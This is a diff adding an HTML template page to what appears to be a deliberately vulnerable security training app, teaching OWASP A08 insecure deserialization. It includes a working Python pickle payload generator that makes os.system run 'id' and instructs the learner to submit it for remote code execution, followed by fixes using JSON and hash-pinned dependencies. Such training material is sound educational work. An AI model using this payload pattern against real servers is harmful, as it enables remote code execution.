@@ -1,0 +1,95 @@
+{% extends "base.html" %}
+{% block title %}A08 - Integrity Failures{% endblock %}
+{% block a08_active %}active{% endblock %}
+{% block content %}
+<div class="vuln-tag">⚠️ A08:2021 — SOFTWARE & DATA INTEGRITY FAILURES &nbsp;|&nbsp; <span style="color:var(--orange);">HIGH</span></div>
+<h1>Software & Data Integrity Failures</h1>
+<p class="text-dim" style="margin-bottom:2rem;">Deserializing untrusted data without verification — attackers can execute arbitrary code on the server.</p>
+
+<div class="explain-panel">
+  <div class="card-header">🧠 WHAT IS IT?</div>
+  <p>When applications deserialize data from untrusted sources, attackers can craft malicious objects that execute code during deserialization. Python's <code>pickle</code> module is notorious for this — it can execute arbitrary Python during deserialization.</p>
+  <p>If you deserialize untrusted pickle data, the attacker runs code on your server. Full stop.</p>
+</div>
+
+<div class="attack-panel">
+  <div class="card-header">💥 ATTACK — Insecure Deserialization with pickle</div>
+  <div class="grid-2">
+    <div>
+      <p>The app accepts base64-encoded pickle data for "user preferences." Craft a malicious pickle payload that executes a command on the server.</p>
+      <div style="background:var(--bg3);border:1px solid var(--border);border-radius:4px;padding:1rem;font-family:var(--font-mono);font-size:0.78rem;line-height:2;margin:1rem 0;">
+        <div class="text-dim">Generate a safe payload and test it:</div>
+        <div class="text-green">1. Visit /load-prefs</div>
+        <div class="text-green">2. Copy the auto-generated safe example</div>
+        <div class="text-green">3. Paste and submit → server loads it</div>
+        <div style="margin-top:0.5rem;" class="text-dim">Malicious payload (run this LOCALLY):</div>
+        <pre style="font-size:0.72rem;">python3 -c "
+import pickle, base64, os
+class Exploit(object):
+    def __reduce__(self):
+        return (os.system, ('id',))
+print(base64.b64encode(
+    pickle.dumps(Exploit())
+).decode())"</pre>
+        <div class="text-red">→ Paste output → RCE on server!</div>
+      </div>
+      <a href="/load-prefs" target="_blank" class="btn btn-attack">⚡ Go to Deserialization Page</a>
+    </div>
+    <div>
+      <h3>Why pickle is dangerous:</h3>
+      <pre><span class="text-dim"># pickle.loads() calls __reduce__
+# Attackers control what it returns
+# Including os.system()!</span>
+
+<span class="code-yellow">class</span> Exploit:
+    <span class="code-yellow">def</span> __reduce__(self):
+        <span class="text-dim"># This runs ON THE SERVER</span>
+        <span class="code-yellow">return</span> (os.system, (<span class="code-cyan">'id'</span>,))
+
+pickle.loads(attacker_data)
+<span class="text-red">→ os.system("id") runs on server!
+→ Full Remote Code Execution</span></pre>
+    </div>
+  </div>
+</div>
+
+<div class="fix-panel">
+  <div class="card-header">🛡️ HOW TO FIX INTEGRITY FAILURES</div>
+  <div class="grid-2">
+    <div>
+      <h3>Never use pickle for untrusted data</h3>
+      <pre><span class="text-red"># NEVER do this with user data</span>
+obj = pickle.loads(user_data)
+
+<span class="text-green"># Use JSON instead — safe by design</span>
+<span class="code-yellow">import</span> json
+prefs = json.loads(user_data)
+<span class="text-dim"># JSON cannot execute code — ever</span>
+
+<span class="text-green"># Validate the structure too</span>
+allowed = {<span class="code-cyan">'theme'</span>, <span class="code-cyan">'lang'</span>}
+<span class="code-yellow">if</span> set(prefs.keys()) - allowed:
+    raise ValueError(<span class="code-cyan">"Invalid data"</span>)</pre>
+    </div>
+    <div>
+      <h3>Verify software integrity</h3>
+      <pre><span class="text-green"># Pin deps with hashes in requirements.txt</span>
+Flask==2.3.2 \
+  --hash=sha256:a4c702...
+
+<span class="text-green"># Verify before installing</span>
+pip install -r requirements.txt
+
+<span class="text-green"># For CI/CD pipelines:
+# Sign releases
+# Verify checksums of downloads
+# Use SBOM (Software Bill of Materials)</span></pre>
+    </div>
+  </div>
+</div>
+
+<div class="flex gap2" style="margin-top:1rem;">
+  <a href="/vuln/a07" class="btn btn-ghost">← A07</a>
+  <a href="/vuln/a09" class="btn btn-green">Next: A09 Logging Failures →</a>
+</div>
+{% endblock %}
